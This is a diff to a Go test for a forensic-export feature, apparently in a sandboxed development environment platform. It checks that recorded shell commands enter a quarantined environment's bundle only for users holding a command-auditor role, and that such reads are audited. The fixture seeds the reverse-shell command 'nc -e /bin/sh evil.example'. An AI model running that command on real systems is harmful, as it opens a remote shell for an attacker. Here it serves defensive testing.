@@ -21,6 +21,7 @@ import (
 
 	"github.com/mchrisgm/iglu-code/internal/agentapi"
 	"github.com/mchrisgm/iglu-code/internal/audit"
+	"github.com/mchrisgm/iglu-code/internal/commandaudit"
 	"github.com/mchrisgm/iglu-code/internal/forensics"
 	"github.com/mchrisgm/iglu-code/internal/igloos"
 	"github.com/mchrisgm/iglu-code/internal/keyring"
@@ -68,6 +69,11 @@ func TestSecurityWritesASignedForensicBundleOfAQuarantinedIgloo(t *testing.T) {
 		t.Errorf("without a path = %d %s", rec.Code, rec.Body)
 	}
 	s.forensics.Dir = dir
+	s.commands = commandaudit.New(pool, s.audit, func() ([]string, error) { return agentapi.DefaultRedaction, nil })
+	if _, err := pool.Exec(ctx, `INSERT INTO command_events (id, igloo_id, igloo_name, user_id, at, received_at, tty, cwd, exit_code, command)
+		SELECT gen_random_uuid(), id, name, owner_id, now(), now(), '/dev/pts/0', '/home/dev', 0, 'nc -e /bin/sh evil.example' FROM igloos WHERE id::text = $1`, id); err != nil {
+		t.Fatal(err)
+	}
 	// The connection log is in the database, so a restart or a second server loses nothing.
 	if _, err := pool.Exec(ctx, `INSERT INTO egress_decisions (igloo_id, user_id, host, port, reason, minute, count)
 		SELECT id, owner_id, 'evil.example', 443, 'not_allowed', '2026-12-21T10:00:00Z', 3 FROM igloos WHERE id::text = $1`, id); err != nil {
@@ -150,6 +156,22 @@ func TestSecurityWritesASignedForensicBundleOfAQuarantinedIgloo(t *testing.T) {
 	var n int
 	if err := pool.QueryRow(ctx, "SELECT count(*) FROM audit_events WHERE action = 'igloo.forensic_export' AND target_id = $1", id).Scan(&n); err != nil || n != 1 {
 		t.Errorf("%d igloo.forensic_export records, %v", n, err)
+	}
+	// Harry is not a command auditor, so the commands are named and left out.
+	if files["command-events.json"] != nil || !slices.ContainsFunc(m.NotIncluded, func(n forensics.Missing) bool { return n.What == "command events" }) {
+		t.Errorf("commands without command_audit.read: %s, not_included %+v", files["command-events.json"], m.NotIncluded)
+	}
+	if _, err := pool.Exec(ctx, `INSERT INTO role_assignments (role_id, principal_type, principal_id)
+		SELECT r.id, 'user', u.id::text FROM roles r, users u WHERE r.name = 'command_auditor' AND u.display_name = 'Harry Hill'`); err != nil {
+		t.Fatal(err)
+	}
+	s.forensics.Now = func() time.Time { return time.Now().Add(time.Minute) } // another file name
+	got = decode[ForensicBundle](t, send(s, http.MethodPost, base+"/forensic-export", `{"reason":"Case 41"}`, signIn(t, s, "microsoft", "harry")))
+	if c := string(readTar(t, got.File)["command-events.json"]); !strings.Contains(c, "nc -e") {
+		t.Errorf("command-events.json %q", c)
+	}
+	if log := strings.Join(events(t, pool), "\n"); strings.Count(log, "command_audit.read success") != 1 {
+		t.Error("the read of the commands is not audited once")
 	}
 }
 
